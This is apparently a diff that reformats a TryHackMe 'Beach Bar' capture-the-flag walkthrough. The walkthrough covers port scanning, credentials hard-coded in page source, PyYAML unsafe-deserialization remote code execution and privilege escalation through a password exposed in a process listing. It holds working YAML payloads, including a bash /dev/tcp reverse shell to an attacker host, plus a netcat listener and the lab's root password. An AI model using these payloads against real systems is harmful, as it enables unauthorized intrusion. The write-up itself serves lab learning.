@@ -1,151 +1,169 @@
-**Beach Bar**
+<h1 align="center"><font color="#ff69b4">Beach Bar</font></h1>
 
-At the Beach Bar, even shell access is complimentary. The jukebox takes
-requests. Any kind.
+<p align="center"><font color="#ff69b4"><strong>TryHackMe Walkthrough</strong></font></p>
 
-<img src="./assets5/image1.png"
-style="width:5.44868in;height:4.44854in" />
+> **At the Beach Bar, even shell access is complimentary.**
+>
+> The jukebox takes requests. Any kind.
 
-<img src="./assets5/image2.png"
-style="width:5.50077in;height:1.73983in" />
+## Overview
 
-The first step in this CTf is to find the open ports, which I did using
-Nmap
+This challenge begins with a web application running on a Linux target. The route to root access involves:
 
-Nmap -sCV IP_ADRESS
+1. Enumerating open ports
+2. Finding a hidden directory and web credentials
+3. Exploiting unsafe YAML deserialization
+4. Establishing a reverse shell
+5. Escalating privileges
 
-<img src="./assets5/image3.png"
-style="width:5.184in;height:3.20367in" />
+<img src="./assets5/image1.png" style="width:5.44868in;height:4.44854in" />
 
-Ports found:
+<img src="./assets5/image2.png" style="width:5.50077in;height:1.73983in" />
 
-1.  22 SSh
+## 1. Port and Service Enumeration
 
-2.  80 http gunicorn
+I started by scanning the target with Nmap:
 
-There are no special ports here, but it does show i can just open the
-web page and it should work.
+```bash
+nmap -sCV <TARGET_IP>
+```
 
-The next step, because it’s a web site, i wanted to find any hidden
-directories. I found one which was open to the public and a few which
-were behind a login page probably.
+<img src="./assets5/image3.png" style="width:5.184in;height:3.20367in" />
 
-<img src="./assets5/image4.png"
-style="width:5.02873in;height:2.95394in" />
+**Open ports:**
 
-I open the web app, and it immediately opened the login page, so it does
-work and the landing page is the login page.
+| Port | Service | Details |
+|---:|---|---|
+| 22 | SSH | OpenSSH |
+| 80 | HTTP | Gunicorn |
 
-To find credentials the first thing I wanted to do it to try my luck
-with hard coded credentials. I opened the code source.
+## 2. Web Directory Enumeration
 
-<img src="./assets5/image5.png"
-style="width:6.26806in;height:3.74444in" />
+There are no unusual ports, so the next step was to examine the web application and search for hidden directories.
 
-While going over the page I spotted a massage that was left here by the
-developers. It had a username and password, great.
+Several directories appeared, including one that was publicly accessible and others protected by a login page.
 
-This is clearly a problematic thing to do:
+<img src="./assets5/image4.png" style="width:5.02873in;height:2.95394in" />
 
-1.  Never hard code credentials
+Opening the application redirected to the login page.
 
-2.  Never use credentials which are very short and same for username and
-    password. It would have been very to brute force this if we tried.
+## 3. Finding the Login Credentials
 
-<img src="./assets5/image6.png"
-style="width:6.26806in;height:2.22292in" />
+I checked the source code for hard-coded credentials. The developers had left a username and password in the page.
 
-Upon logging in , I saw that there are a few options:
+<img src="./assets5/image5.png" style="width:6.26806in;height:3.74444in" />
 
-1.  Floor – main page
+I found the credentials left in the source:
 
-2.  Import – for placing a song list for the music box
+<img src="./assets5/image6.png" style="width:6.26806in;height:2.22292in" />
 
-3.  Export – getting a yaml music play list.
+> **Security issue:** Credentials should never be hard-coded. Short credentials that are identical for the username and password are especially easy to guess or brute-force.
 
-<img src="./assets5/image7.png"
-style="width:6.26806in;height:0.56458in" />
+## 4. Exploring the Application
 
-Once you upload the list, you can see that it loaded it to the server
-without checking or requiring validation off who I was.
+After logging in, the application provided these options:
 
-<img src="./assets5/image8.png"
-style="width:6.26806in;height:5.65347in" />
+| Option | Purpose |
+|---|---|
+| Floor | Main page |
+| Import | Upload a song list |
+| Export | Download a YAML playlist |
 
-Because the list was YAML, I was looked online to see what I could find.
-And I saw a vulnerability that might help.
+<img src="./assets5/image7.png" style="width:6.26806in;height:0.56458in" />
 
-The YAML tag **!!python/object/apply:subprocess.check_output** is a
-classic insecure deserialization gadget in Python's PyYAML library that
-achieves **Remote Code Execution (RCE)** when untrusted YAML is parsed
-with an unsafe loader.
+The import feature accepted a playlist without validating who could upload it or what the file contained.
 
-To test it, I simply tried to get some information. And it worked. There
-is one more vuln to consider in the list. I wasn’t validated, the format
-wasn’t validated and content wasn’t validated. Triple threat found.
+<img src="./assets5/image8.png" style="width:6.26806in;height:5.65347in" />
 
-<img src="./assets5/image9.png"
-style="width:6.26806in;height:5.83542in" />
+## 5. YAML Deserialization and Initial RCE
 
-The next step was to create a revshell and see what I get, i used this
-shell:
+Because the application used YAML, I investigated PyYAML deserialization behavior and tested the following gadget:
 
+```yaml
+!!python/object/apply:subprocess.check_output
+```
+
+This tag can achieve remote code execution when an unsafe YAML loader processes untrusted input.
+
+I used it to collect basic system information, and the payload executed successfully.
+
+<img src="./assets5/image9.png" style="width:6.26806in;height:5.83542in" />
+
+### Vulnerabilities Identified
+
+- The YAML input was not type-validated.
+- The file format was not validated.
+- The uploaded content was not validated.
+- The application did not require sufficient authorization checks.
+
+### Reverse Shell
+
+I prepared a reverse shell payload:
+
+```yaml
 !!python/object/apply:os.system
+["bash -c 'bash -i >& /dev/tcp/<ATTACKER_IP>/4444 0>&1'"]
+```
 
-\["bash -c 'bash -i \>& /dey/tcp/10.145.102.155/4444 0\>&1'"\]
+I started a listener on my attacker machine:
 
-I opened a listener on my system:
+```bash
+nc -lvnp 4444
+```
 
-Nc -lvnp 4444
+The payload opened a shell on the target:
 
-And there is an open shell on the system:
+<img src="./assets5/image10.png" style="width:6.26806in;height:3.98055in" />
 
-<img src="./assets5/image10.png"
-style="width:6.26806in;height:3.98056in" />
+## 6. User Flag
 
-After looking around for a minute, I was able to find the user flag 😊
+After exploring the system, I located the user flag.
 
-<img src="./assets5/image11.png"
-style="width:6.26806in;height:1.76944in" />
+<img src="./assets5/image11.png" style="width:6.26806in;height:1.76944in" />
 
-The next step was to find the root flag, for that I needed a privilege
-escalation plan.
+## 7. Stabilizing the Shell
 
-I wanted to get a more stable shell, it did take a few attempts to get
-it right abut it worked.
+To get a more stable shell, I spawned a pseudo-terminal:
 
-Python3 -c ‘import pty;pty.spawn(“/bin/bash”)’
+```bash
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+```
 
-<img src="./assets5/image12.png"
-style="width:6.26806in;height:0.70556in" />
+<img src="./assets5/image12.png" style="width:6.26806in;height:0.70556in" />
 
-After that I pressed: ctrl +z to move the shell to the background and
-then typed:
+I moved the shell to the background with `Ctrl+Z`, then ran:
 
+```bash
 stty raw -echo
+fg
+```
 
-Even though you can’t see it I typed fg (foreground) to get the shell
-back.
+<img src="./assets5/image13.png" style="width:6.26806in;height:1.79375in" />
 
-<img src="./assets5/image13.png"
-style="width:6.26806in;height:1.79375in" />
+## 8. Privilege Escalation
 
-After I got back a stable shell, I started looking process on the
-system. But there were a lot of then, so I knew there was clue about
-jukebox, so I narrowed down the search for that name and found something
-interesting. There was yet another exposed password.
+With a stable shell, I searched the running processes for references to the jukebox. This led to an exposed password:
 
+```text
 Password: SunsetSpritz2024!
+```
 
-<img src="./assets5/image14.png"
-style="width:6.26806in;height:0.64375in" />
+<img src="./assets5/image14.png" style="width:6.26806in;height:0.64375in" />
 
-I tried it to switch to the root user, and it worked.
+I used the password to switch to the root account:
 
-<img src="./assets5/image15.png"
-style="width:5.26115in;height:1.14599in" />
+```bash
+su root
+```
 
-There is the root flag 😊
+<img src="./assets5/image15.png" style="width:5.26115in;height:1.14599in" />
 
-<img src="./assets5/image16.png"
-style="width:6.21962in;height:0.69801in" />
+## 9. Root Flag
+
+The root flag was located after the privilege escalation succeeded.
+
+<img src="./assets5/image16.png" style="width:6.21962in;height:0.69801in" />
+
+<hr>
+
+<p align="center"><font color="#ff69b4"><strong>Beach Bar complete</strong></font></p>
